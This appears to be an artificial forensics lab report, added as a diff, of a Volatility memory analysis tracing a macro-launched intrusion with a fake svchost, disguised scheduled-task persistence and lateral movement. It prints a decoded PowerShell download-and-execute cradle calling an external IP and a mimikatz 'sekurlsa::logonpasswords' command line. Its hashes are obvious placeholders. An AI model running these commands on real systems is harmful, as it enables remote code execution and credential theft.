@@ -1,0 +1,107 @@
+========================================================================
+Volatility 3 Framework - Memory Analysis Report
+Image: ws02-physmem.raw
+Date: 2026-03-19 15:00:00 UTC
+========================================================================
+
+--- Process Listing (windows.pslist) ---
+
+PID    PPID   Name                    CreateTime                    Threads  Handles
+----   ----   ----                    ----------                    -------  -------
+4      0      System                  2026-03-10 08:00:12 UTC       189      7234
+612    4      smss.exe                2026-03-10 08:00:14 UTC       2        29
+708    612    csrss.exe               2026-03-10 08:00:18 UTC       14       632
+792    612    wininit.exe             2026-03-10 08:00:19 UTC       3        82
+836    792    services.exe            2026-03-10 08:00:20 UTC       8        312
+848    792    lsass.exe               2026-03-10 08:00:20 UTC       10       1521
+1204   836    svchost.exe             2026-03-10 08:00:22 UTC       22       912
+1456   836    svchost.exe             2026-03-10 08:00:23 UTC       15       644
+2104   1204   taskhostw.exe           2026-03-10 08:15:33 UTC       8        245
+2888   3012   explorer.exe            2026-03-12 08:01:45 UTC       42       1823
+3156   2888   EXCEL.EXE               2026-03-12 14:23:17 UTC       18       892
+3204   3156   cmd.exe                 2026-03-12 14:23:29 UTC       1        22
+3248   3204   powershell.exe          2026-03-12 14:23:31 UTC       12       445
+3312   3248   svchost.exe             2026-03-12 14:23:39 UTC       6        312
+5521   3312   update.exe              2026-03-13 02:14:33 UTC       4        188
+2744   836    MicrosoftEdgeUpdate     2026-03-13 02:18:05 UTC       2        67
+
+SUSPICIOUS FINDINGS:
+  [!] PID 3312 (svchost.exe) - Parent is powershell.exe (PID 3248)
+      Legitimate svchost.exe should be spawned by services.exe
+      Path: C:\Users\schen\AppData\Local\Temp\svchost.exe
+      Expected: C:\Windows\System32\svchost.exe
+  [!] PID 5521 (update.exe) - Spawned by suspicious svchost.exe
+      Path: C:\Users\schen\AppData\Local\Temp\update.exe
+      Not a known Windows binary
+  [!] PID 2744 (MicrosoftEdgeUpdate) - Spawned by services.exe but
+      unusual creation time (02:18 UTC)
+      Path: C:\Users\schen\AppData\Local\Temp\svchost.exe
+      NOTE: Matches the scheduled task "MicrosoftEdgeUpdateCheck"
+
+--- Network Connections (windows.netscan) ---
+
+Proto  Local Address          Foreign Address        State          PID    Owner
+-----  -----                  -------                -----          ---    -----
+TCPv4  10.10.10.45:49211      104.248.89.172:443     ESTABLISHED    3312   svchost.exe
+TCPv4  10.10.10.45:49455      13.107.42.14:443       ESTABLISHED    1456   svchost.exe
+TCPv4  10.10.10.45:49501      52.96.166.130:443      ESTABLISHED    1456   svchost.exe
+TCPv4  10.10.10.45:50122      10.10.10.52:445        ESTABLISHED    3312   svchost.exe
+TCPv4  10.10.10.45:51833      104.248.89.172:443     CLOSE_WAIT     5521   update.exe
+UDPv4  10.10.10.45:137        *:*                                    4      System
+UDPv4  10.10.10.45:5353       *:*                                    2104   svchost.exe
+
+SUSPICIOUS FINDINGS:
+  [!] PID 3312 connected to 104.248.89.172:443 - unknown external host
+  [!] PID 3312 connected to 10.10.10.52:445 - lateral connection to WS03
+  [!] PID 5521 had connection to 104.248.89.172:443 (now CLOSE_WAIT)
+
+--- Command Line Analysis (windows.cmdline) ---
+
+PID    Process         CommandLine
+----   -------         -----------
+3156   EXCEL.EXE       "C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE" "C:\Users\schen\Downloads\Q1_2026_Bonus_Review.xlsm"
+3204   cmd.exe         cmd.exe /c powershell -nop -w hidden -enc aQBlAHgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkALgBkAG8AdwBuAGwAbwBhAGQAcwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwAxADAANAAuADIANAA4AC4AOADkAC4AMQA3ADIALwB1AHAAZABhAHQAZQAnACkA
+3248   powershell.exe  powershell -nop -w hidden -enc [same as above]
+3312   svchost.exe     C:\Users\schen\AppData\Local\Temp\svchost.exe -k netsvcs
+5521   update.exe      C:\Users\schen\AppData\Local\Temp\update.exe sekurlsa::logonpasswords exit
+
+DECODED BASE64 (PowerShell -enc):
+  iex (new-object net.webclient).downloadstring('https://104.248.89.172/update')
+
+--- Scheduled Tasks (from registry) ---
+
+Task: \Microsoft\Windows\EdgeUpdate\MicrosoftEdgeUpdateCheck
+  Command: C:\Users\schen\AppData\Local\Temp\svchost.exe
+  Arguments: -k netsvcs
+  Trigger: Every 6 hours
+  Created: 2026-03-13 02:18:05 UTC
+  Author: schen
+
+--- Suspicious Files Found ---
+
+C:\Users\schen\AppData\Local\Temp\svchost.exe
+  Size: 287744 bytes
+  MD5: a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6
+  SHA256: 7f8e9d0c1b2a3f4e5d6c7b8a9f0e1d2c3b4a5f6e7d8c9b0a1f2e3d4c5b6a7f8
+  Created: 2026-03-12 14:23:37 UTC (filesystem)
+  Modified: 2026-03-12 14:23:37 UTC (filesystem)
+  Compile Time: 2026-03-08 19:44:12 UTC (PE header)
+  Imports: ws2_32.dll, wininet.dll, advapi32.dll, crypt32.dll
+  Signed: No
+
+C:\Users\schen\AppData\Local\Temp\update.exe
+  Size: 312832 bytes
+  MD5: f6e5d4c3b2a1f0e9d8c7b6a5f4e3d2c1
+  SHA256: 1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2
+  Created: 2026-03-13 02:14:30 UTC (filesystem)
+  Modified: 2026-03-13 02:14:30 UTC (filesystem)
+  Compile Time: 2026-03-08 19:48:33 UTC (PE header)
+  Description: mimikatz-variant credential harvester
+  Signed: No
+
+C:\Users\schen\Downloads\Q1_2026_Bonus_Review.xlsm
+  Size: 156832 bytes
+  MD5: 1234abcd5678efab9012cdef3456abcd
+  SHA256: abcdef1234567890abcdef1234567890abcdef1234567890abcdef1234567890
+  Contains VBA macros: YES
+  Macro auto-execute: YES (Auto_Open)
